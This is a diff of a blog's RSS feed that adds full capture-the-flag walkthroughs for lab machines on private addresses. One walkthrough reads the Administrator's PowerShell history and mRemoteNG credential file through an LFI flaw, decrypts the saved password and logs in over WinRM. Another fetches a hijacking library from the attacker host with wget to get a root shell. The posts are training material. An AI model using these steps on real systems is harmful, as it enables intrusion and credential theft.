+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Connection - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/connection/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/connection/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Hard&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Windows&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.12&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the LFI vulnerability, recover the Administrator&amp;rsquo;s credentials, and obtain Administrator access through WinRM.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify exposed ports and running services.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.12 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE       REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp    open  http          syn-ack Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.2.12)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn   syn-ack Microsoft Windows netbios-ssn
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds? syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;47001/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49664/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49665/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49666/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49667/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49668/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49669/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49670/tcp open  msrpc         syn-ack Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed several interesting services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the VulNyx Connection machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>VulNyx</code></li>
+<li><strong>Difficulty</strong>: <code>Hard</code></li>
+<li><strong>OS</strong>: <code>Windows</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.12</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the LFI vulnerability, recover the Administrator&rsquo;s credentials, and obtain Administrator access through WinRM.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<p>I started with RustScan to identify exposed ports and running services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.12 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE       REASON  VERSION
+</span></span><span style="display:flex;"><span>80/tcp    open  http          syn-ack Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.2.12)
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn   syn-ack Microsoft Windows netbios-ssn
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds? syn-ack
+</span></span><span style="display:flex;"><span>5985/tcp  open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>47001/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49665/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49666/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49667/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49668/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49669/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49670/tcp open  msrpc         syn-ack Microsoft Windows RPC
+</span></span></code></pre></div><p>The scan revealed several interesting services:</p>
+<ul>
+<li><strong>80/tcp:</strong> Apache 2.4.58 running on Windows with PHP 8.2.12.</li>
+<li><strong>135/tcp:</strong> Microsoft RPC.</li>
+<li><strong>139/tcp:</strong> NetBIOS.</li>
+<li><strong>445/tcp:</strong> SMB.</li>
+<li><strong>5985/tcp:</strong> WinRM.</li>
+<li><strong>47001/tcp:</strong> Microsoft HTTPAPI.</li>
+<li><strong>49664-49670/tcp:</strong> Dynamic RPC ports.</li>
+</ul>
+<p>The NetBIOS information revealed the machine name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>CONNECTION
+</span></span></code></pre></div><p>SMB signing was enabled but not required.</p>
+<p>The web server looked like the most interesting starting point, so I decided to investigate HTTP first.</p>
+<p><img alt="HTTP service" loading="lazy" src="/images/vulnyx/connection/http.png"></p>
+<h3 id="smb-enumeration">SMB Enumeration</h3>
+<p>I started by checking the SMB version and server information using NetExec.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.10.10.12
+</span></span></code></pre></div><p><img alt="Checking SMB version" loading="lazy" src="/images/vulnyx/connection/check_version.png"></p>
+<p>I also attempted to list available shares anonymously.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient -NL //10.10.10.12/
+</span></span></code></pre></div><p>However, anonymous share enumeration was not allowed.</p>
+<p><img alt="SMBClient enumeration" loading="lazy" src="/images/vulnyx/connection/smbclient.png"></p>
+<p>I tried another approach using smbmap:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbmap --no-banner -H 10.10.10.12
+</span></span></code></pre></div><p>This did not reveal anything useful either.</p>
+<p><img alt="SMBMap enumeration" loading="lazy" src="/images/vulnyx/connection/smbmap.png"></p>
+<p>Since SMB was not providing useful information, I decided to continue investigating the web application.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="discovering-local-file-inclusion">Discovering Local File Inclusion</h3>
+<p>The website was accessible and appeared to be functioning correctly.</p>
+<p>While browsing its pages, I checked the About Us section and noticed something interesting about the URL:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.12/page.php?section=about.html
+</span></span></code></pre></div><p>The <code>section</code> parameter looked suspicious because it appeared to control which page was loaded.</p>
+<p>My first thought was Local File Inclusion (LFI).</p>
+<p><img alt="Discovering LFI" loading="lazy" src="/images/vulnyx/connection/90_lfi.png"></p>
+<p>I tested the parameter using a Windows path wordlist and discovered that the following file could be accessed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u <span style="color:#e6db74">&#39;http://10.10.10.12/page.php?section=FUZZ&#39;</span> -w /usr/share/seclist/Fuzzing/LFI/Windows/Windows-Paths.txt -ac
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C:\Windows\System32\drivers\etc\hosts
+</span></span></code></pre></div><p>I confirmed that the file contents could be retrieved through the vulnerable parameter.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#39;http://10.10.10.12/page.php?section=C:\Windows\System32\drivers\etc\hosts&#39;</span>
+</span></span></code></pre></div><p><img alt="Reading the Windows hosts file" loading="lazy" src="/images/vulnyx/connection/etc_hosts.png"></p>
+<p>This confirmed that the application was vulnerable to LFI.</p>
+<h3 id="searching-for-interesting-files">Searching for Interesting Files</h3>
+<p>Instead of immediately brute-forcing random file paths, I decided to follow the same approach I usually use on Unix-Like machines.</p>
+<p>One of the first things I check during Unix-Like enumeration is shell history.</p>
+<p>Windows has a similar concept through PowerShell&rsquo;s PSReadLine history file.</p>
+<p>I checked the Administrator&rsquo;s history at:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+</span></span></code></pre></div><p><img alt="Administrator PowerShell history" loading="lazy" src="/images/vulnyx/connection/history.png"></p>
+<p>It worked!</p>
+<p>I discovered the following commands in the Administrator&rsquo;s PowerShell history:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>whoami
+</span></span><span style="display:flex;"><span>ipconfig
+</span></span><span style="display:flex;"><span>cd C:\Users\Administrator\Desktop\
+</span></span><span style="display:flex;"><span>msiexec.exe /i <span style="color:#e6db74">&#34;.\mRemoteNG-Installer-1.76.20.24615.msi&#34;</span>
+</span></span><span style="display:flex;"><span>Remove-Item <span style="color:#e6db74">&#34;.\mRemoteNG-Installer-1.76.20.24615.msi&#34;</span> -Force
+</span></span><span style="display:flex;"><span>Restart-Computer -Force
+</span></span></code></pre></div><p>This was an interesting discovery.</p>
+<p>The Administrator had installed <strong>mRemoteNG</strong>, a remote connection management application used to manage connections such as RDP, SSH, VNC, and other protocols.</p>
+<p>This gave me a new direction to investigate.</p>
+<h3 id="finding-the-mremoteng-configuration-file">Finding the mRemoteNG Configuration File</h3>
+<p>I searched online for the default mRemoteNG configuration file location.</p>
+<p>I found that the configuration file is typically stored at:</p>
+<p><img alt="Discovering the mRemoteNG configuration" loading="lazy" src="/images/vulnyx/connection/google.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C:\Users\&lt;USERNAME&gt;\AppData\Roaming\mRemoteNG\confCons.xml
+</span></span></code></pre></div><p>Since the Administrator had installed mRemoteNG, I checked the corresponding path in the Administrator&rsquo;s profile.</p>
+<p>The file was accessible through the LFI vulnerability, so I downloaded it for inspection.</p>
+<p>The configuration file contained saved connection information.</p>
+<p>After inspecting the XML file, I discovered an encrypted Administrator password.</p>
+<p><img alt="Encrypted mRemoteNG password" loading="lazy" src="/images/vulnyx/connection/enc_pass.png"></p>
+<p>The encrypted value was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>RUQ0nzfeIV11g9eDodO74bdInTIu3LE0OAn3P+tWkNKEoAJWViqGx1us4kMsy4JmmY37UlrxPREoaYlTT+JY4YCnTlogYypQ
+</span></span></code></pre></div><p>Of course, the password was encrypted, so I needed to find a way to decrypt it.</p>
+<hr>
+<h2 id="credential-recovery">Credential Recovery</h2>
+<h3 id="decrypting-the-mremoteng-password">Decrypting the mRemoteNG Password</h3>
+<p>I searched for tools that could decrypt mRemoteNG configuration passwords.</p>
+<p>During my research, I found this article:</p>
+<p><a href="https://vk9-sec.com/exploiting-mremoteng/">Exploiting mRemoteNG</a></p>
+<p>It referenced a Python tool called:</p>
+<p><a href="https://github.com/haseebT/mRemoteNG-Decrypt">mRemoteNG-Decrypt</a></p>
+<p>I cloned the repository:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>git clone https://github.com/haseebT/mRemoteNG-Decrypt
+</span></span></code></pre></div><p>The tool was a relatively small Python script, consisting of approximately 48 lines.</p>
+<p>I created a virtual environment and installed its dependencies.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -m venv mRemoteNG-Decrypt/.venv
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>source mRemoteNG-Decrypt/.venv/bin/activate
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>python -m pip install pycryptodomex
+</span></span></code></pre></div><p><strong>Note:</strong> The script imports <code>Cryptodome.Cipher</code>, so <code>pycryptodomex</code> is required rather than <code>pycryptodome</code>.</p>
+<p>I then used the tool to decrypt the recovered password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python mRemoteNG-Decrypt/mremoteng_decrypt.py -s <span style="color:#e6db74">&#39;ENCRYPTED_PASSWORD&#39;</span>
+</span></span></code></pre></div><p><img alt="Decrypting the password" loading="lazy" src="/images/vulnyx/connection/dec_pass.png"></p>
+<p>The decrypted password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>TheConnectionPassword123
+</span></span></code></pre></div><p>This appeared to be the Administrator&rsquo;s password.</p>
+<hr>
+<h2 id="administrator-access">Administrator Access</h2>
+<h3 id="connecting-through-winrm">Connecting Through WinRM</h3>
+<p>Since port 5985 was open, I decided to try authenticating through WinRM using the recovered credentials.</p>
+<p>I used <code>evil-winrm-py</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py --ip 10.10.10.12 --user administrator --password <span style="color:#e6db74">&#39;TheConnectionPassword123&#39;</span>
+</span></span></code></pre></div><p>The authentication was successful!</p>
+<p><img alt="Successful WinRM connection" loading="lazy" src="/images/vulnyx/connection/evil_winrm.png"></p>
+<p>I now had a shell as Administrator.</p>
+<h3 id="retrieving-the-flags">Retrieving the Flags</h3>
+<p>After obtaining Administrator access, I checked the Desktop directory.</p>
+<p>I found the flags there.</p>
+<p><img alt="Flags" loading="lazy" src="/images/vulnyx/connection/flags.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover exposed services.</li>
+<li>Identify Apache running on Windows with PHP 8.2.12.</li>
+<li>Enumerate SMB, but discover that anonymous access is restricted.</li>
+<li>Investigate the web application.</li>
+<li>Discover an LFI vulnerability through the <code>section</code> parameter.</li>
+<li>Use LFI to read the Administrator&rsquo;s PowerShell history.</li>
+<li>Discover that mRemoteNG had been installed.</li>
+<li>Locate the Administrator&rsquo;s mRemoteNG configuration file.</li>
+<li>Recover the encrypted Administrator password.</li>
+<li>Decrypt the password using mRemoteNG-Decrypt.</li>
+<li>Authenticate through WinRM.</li>
+<li>Obtain Administrator access and retrieve the flags.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Always investigate suspicious URL parameters, especially those that appear to load files or pages.</li>
+<li>Windows LFI testing should include Windows-specific file paths.</li>
+<li>Do not forget Windows PowerShell history files during enumeration.</li>
+<li>PowerShell history can reveal previous administrative activities, installed applications, and potentially sensitive information.</li>
+<li>Remote connection managers such as mRemoteNG may store sensitive connection credentials.</li>
+<li>Encrypted credentials in application configuration files should not automatically be considered safe.</li>
+<li>Always check WinRM when ports 5985 or 5986 are exposed.</li>
+<li>SMB enumeration is worth investigating, even when anonymous access is restricted.</li>
+</ul>
+<p>This machine was a great example of how a simple LFI vulnerability can lead to sensitive information disclosure and eventually full administrative access.</p>
+<p>The most interesting part for me was discovering the Administrator&rsquo;s PowerShell history. Instead of blindly searching for files, checking what the Administrator had previously done gave me a clear direction and led me directly to the mRemoteNG configuration file.</p>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Administrator:TheConnectionPassword123
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user: b9119ed110ad3219000910942d111af1
+</span></span><span style="display:flex;"><span>root: 6b74258c9e58df62317ed9ae6521637f
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Printer - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/printer/</link>
       <pubDate>Mon, 13 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/printer/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.22&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through an exposed NFS share, and escalate privileges by abusing an insecure log archiving script.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/printer/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.22 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh      OpenSSH 8.4p1 Debian
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;111/tcp   open  rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;2049/tcp  open  nfs_acl
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;38975/tcp open  nlockmgr
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;39487/tcp open  mountd
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;48189/tcp open  mountd
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52073/tcp open  mountd
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan showed SSH was available on port &lt;strong&gt;22&lt;/strong&gt; and an exposed &lt;strong&gt;NFS&lt;/strong&gt; service on &lt;strong&gt;2049&lt;/strong&gt;, making NFS the most interesting attack surface.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Printer machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.22</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through an exposed NFS share, and escalate privileges by abusing an insecure log archiving script.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/printer/vm.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.22 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE  VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh      OpenSSH 8.4p1 Debian
+</span></span><span style="display:flex;"><span>111/tcp   open  rpcbind
+</span></span><span style="display:flex;"><span>2049/tcp  open  nfs_acl
+</span></span><span style="display:flex;"><span>38975/tcp open  nlockmgr
+</span></span><span style="display:flex;"><span>39487/tcp open  mountd
+</span></span><span style="display:flex;"><span>48189/tcp open  mountd
+</span></span><span style="display:flex;"><span>52073/tcp open  mountd
+</span></span></code></pre></div><p>The scan showed SSH was available on port <strong>22</strong> and an exposed <strong>NFS</strong> service on <strong>2049</strong>, making NFS the most interesting attack surface.</p>
+<hr>
+<h3 id="network-file-system-nfs">Network File System (NFS)</h3>
+<p>I first checked whether any NFS exports were available.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo showmount -e 10.10.10.22
+</span></span></code></pre></div><p>The output showed that <strong>Lisa&rsquo;s home directory</strong> was exported.</p>
+<p><img alt="Mounted shares" loading="lazy" src="/images/hmv/printer/mount_lisa.png"></p>
+<p>I created a local mount point and mounted the share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo mkdir /mnt/printer
+</span></span><span style="display:flex;"><span>sudo mount -t nfs 10.10.10.22:/home/lisa /mnt/printer
+</span></span></code></pre></div><p>Although the share was mounted successfully, I couldn&rsquo;t modify any files because my local UID didn&rsquo;t match Lisa&rsquo;s.</p>
